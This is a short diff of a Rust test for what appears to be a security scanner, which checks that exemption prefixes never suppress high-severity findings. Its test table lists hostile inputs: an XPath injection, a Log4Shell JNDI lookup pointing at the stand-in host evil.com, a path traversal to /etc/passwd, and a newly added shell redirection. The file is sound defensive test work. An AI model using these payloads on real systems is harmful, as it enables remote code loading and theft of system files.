@@ -332,6 +332,10 @@ fn exemption_prefixes_never_drop_a_high_finding() {
         ("x'] | //password | //a['", ""),
         ("${jndi:ldap://evil.com/a}", ""),
         ("/../../../../etc/passwd", "\n"),
+        // A redirection acts whichever word the shell takes as the command,
+        // so noise glued in front (one sh word with the noise) keeps it
+        // (fuzz, after the POSIX reading of shell commands).
+        ("<in >/tmp/boot.ini", ";"),
     ];
     let soup = "!@#%^*~[]{}?:".repeat(5);
     let mut ctl = Vec::new();
